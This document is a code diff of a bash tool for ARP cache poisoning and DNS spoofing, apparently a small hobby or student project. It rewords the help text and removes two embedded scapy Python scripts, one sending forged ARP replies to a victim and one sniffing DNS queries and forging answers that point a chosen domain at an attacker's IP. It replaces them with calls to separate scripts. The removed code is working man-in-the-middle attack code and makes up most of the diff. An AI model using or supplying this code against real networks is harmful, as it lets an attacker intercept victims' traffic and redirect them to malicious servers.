@@ -14,8 +14,8 @@ usage() {
     echo "  --dryrun              Enable dry-run mode"
     echo ""
     echo "arp options:"
-    echo "  <victim ip>    Required victim to poison"
-    echo "  <corrupt ip>    Required target to poison"
+    echo "  <victim ip>    IP of the machine whose ARP cache will be poisoned"
+    echo "  <corrupt ip>    IP whose associated MAC will be replaced by yours in the ARP cache"
 }
 
 handleHelp() {
@@ -181,39 +181,10 @@ checkPythonDependency() {
     fi
 }
 
-# Creates a python script with scapy to do the ARP poisoning (HOW IS THIS POSSIBLE WITHIN BASH)
-poisonThroughScapy() {
-    local victimIP="$1"
-    local victimMAC="$2"
-    local localMAC="$3"
-    local target="$4"
-
-    checkPythonDependency || exit 1
-
-    python3 - "$victimIP" "$victimMAC" "$localMAC" "$target" <<'PYTHON'
-import scapy.all as scapy
-from scapy.all import ARP
-import sys
-
-victimIP = sys.argv[1]
-victimMAC = sys.argv[2]
-localMAC = sys.argv[3]
-pretendIP = sys.argv[4]
-
-arpPoisonPacket = scapy.Ether(dst=victimMAC)/ARP(
-    op=2,                  # ARP reply ("is-at")
-    psrc=pretendIP,     # pretend to be the website
-    hwsrc=localMAC,          # ...at MY mac
-    pdst=victimIP,     # tell the victim
-    hwdst=victimMAC)
-
-scapy.sendp(arpPoisonPacket)
-PYTHON
-}
-
 # Does ARP Poisoning :D
 arpPoison() {
     local victimIP="$1"
+    local taintIP="$2"
     local localMAC=$(cat "/sys/class/net/eth0/address")
     if [ -z "$localMAC" ]; then
         echo "Error: Could not retrieve local MAC address"
@@ -231,65 +202,19 @@ arpPoison() {
         echo "Error: Could not retrieve victim MAC address"
         return 1
     fi
-    poisonThroughScapy "$victimIP" "$victimMAC" "$localMAC" "$target"
-}
-
-
-# Surprise surprise: creates python script through scapy to perform the dns spoofing
-dnsSpoofThroughScapy() {
-    local targetDomain="$1"     
-    local spoofIP="$2"          
-    local interface="$3"
 
     checkPythonDependency || exit 1
 
-    python3 - "$targetDomain" "$spoofIP" "$interface" <<'PYTHON'
-
-from scapy.all import sniff, sendp, Ether, IP, UDP, DNS, DNSRR, get_if_hwaddr
-import sys
-targetDomain = sys.argv[1]
-spoofIP      = sys.argv[2]
-interface    = sys.argv[3]
-
-def handle(packet):
-    # only DNS queries
-    if not packet.haslayer(DNS) or packet[DNS].qr != 0:
-        return
-    qname = packet[DNS].qd.qname.decode().rstrip('.')
-    if qname != targetDomain:
-        return
-
-    # copy the fields out of the real query
-    txid    = packet[DNS].id
-    srcport = packet[UDP].sport
-    victimIP     = packet[IP].src
-    vMAC    = packet[Ether].src
-    serverIP     = packet[IP].dst
-
-    # build the forged reply
-    forged = (
-        Ether(src=get_if_hwaddr(interface), dst=vMAC) /   
-        IP(src=serverIP, dst=victimIP) /                            # to look like it came from the DNS server
-        UDP(sport=53, dport=srcport) /                    
-        DNS(
-            id=txid,                
-            qr=1, aa=1,              
-            qd=packet[DNS].qd,       # echo the original question section
-            an=DNSRR(rrname=qname, rdata=spoofIP, ttl=300) 
-        )
-    )
-    sendp(forged, iface=interface, verbose=0)
-
-sniff(iface=interface, filter="udp port 53", prn=handle, store=0)
-PYTHON
+    python3 ./scripts/arpPoison.py "$victimIP" "$victimMAC" "$localMAC" "$taintIP"
 }
 
+# Surprise surprise: creates python script through scapy to perform the dns spoofing
 dnsSpoof() {
     local targetDomain="$1"
     local spoofIP="$2"
     local interface="$3"
     echo "DNS spoofing $targetDomain -> $spoofIP -> $interface"
-    dnsSpoofThroughScapy "$targetDomain" "$spoofIP" "$interface"
+    python3 ./scripts/dnsSpoof.py "$targetDomain" "$spoofIP" "$interface"
 }
 
 main() {
